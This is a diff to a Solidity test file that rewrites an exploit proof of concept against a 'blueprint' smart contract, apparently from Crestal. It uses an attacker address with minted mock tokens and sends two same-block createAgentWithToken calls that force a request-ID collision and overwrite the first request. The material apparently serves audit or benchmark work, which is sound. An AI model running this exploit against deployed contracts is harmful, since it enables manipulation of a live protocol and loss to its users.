@@ -3,59 +3,54 @@ pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
 
-interface IBlueprintDeployment_185_L13_r1 {
-    function createProjectIDAndDeploymentRequest(
-        bytes32 projectId,
-        string calldata base64Proposal,
-        string calldata serverURL
-    ) external returns (bytes32 requestID);
-}
-
-contract Batcher_185_L13_r1 {
-    function batch(
-        address target,
-        bytes32 projectId,
-        string calldata base64Proposal,
-        string calldata serverURL
-    ) external returns (bytes32 first, bool secondOk, bytes32 second) {
-        first = IBlueprintDeployment_185_L13_r1(target).createProjectIDAndDeploymentRequest(
-            projectId, base64Proposal, serverURL
-        );
-
-        (bool ok, bytes memory ret) = target.call(
-            abi.encodeWithSelector(
-                IBlueprintDeployment_185_L13_r1.createProjectIDAndDeploymentRequest.selector,
-                projectId,
-                base64Proposal,
-                serverURL
-            )
-        );
-
-        secondOk = ok;
-        if (ok && ret.length >= 32) {
-            second = abi.decode(ret, (bytes32));
-        }
-    }
-}
-
 contract Exploit_185_L13_r1 is ExhibitHarness {
+    address internal constant VICTIM = address(0xBEEF);
+    address internal constant ATTACKER = address(0xCAFE);
+    string internal constant PROPOSAL = "base64Proposal";
+    string internal constant URL = "https://app.crestal.network";
+
+    function _setup() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+
+        mockToken.mint(ATTACKER, 1000e18);
+        vm.prank(ATTACKER);
+        mockToken.approve(address(blueprint), type(uint256).max);
+    }
+
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _impact("cond_specific_timing", 1);
 
-        Batcher_185_L13_r1 batcher = new Batcher_185_L13_r1();
-        bytes32 pid = keccak256("same-block-project");
-        string memory proposal = "eyJ0eXBlIjoiREEifQ==";
-        string memory serverURL = "https://app.crestal.network";
+        _setup();
 
-        (bytes32 first, bool secondOk, bytes32 second) =
-            batcher.batch(address(blueprint), pid, proposal, serverURL);
+        _victim(VICTIM);
+        _attacker(ATTACKER);
+        _protocol(address(blueprint));
+        _measureToken(address(mockToken));
 
-        assertTrue(secondOk, "second createProjectIDAndDeploymentRequest reverted");
-        assertEq(first, second, "requestIDs did not collide");
-        assertEq(
-            blueprint.getLatestDeploymentRequestID(address(batcher)),
-            second,
-            "latest deployment request was not overwritten"
+        vm.startPrank(ATTACKER);
+        bytes32 req1 = blueprint.createAgentWithToken(
+            projectId, PROPOSAL, address(0), URL, address(mockToken)
         );
+
+        bool secondOk;
+        bytes32 req2;
+        try blueprint.createAgentWithToken(
+            projectId, PROPOSAL, address(0), URL, address(mockToken)
+        ) returns (bytes32 r) {
+            secondOk = true;
+            req2 = r;
+        } catch {
+            secondOk = false;
+        }
+        vm.stopPrank();
+
+        assertTrue(secondOk, "second same-block request reverted; no overwrite");
+        assertEq(req2, req1, "requestID collision did not occur");
+
+        vm.prank(workerAddress);
+        bool accepted = blueprint.submitDeploymentRequest(projectId, req1);
+        assertTrue(accepted, "finalization failed");
     }
 }
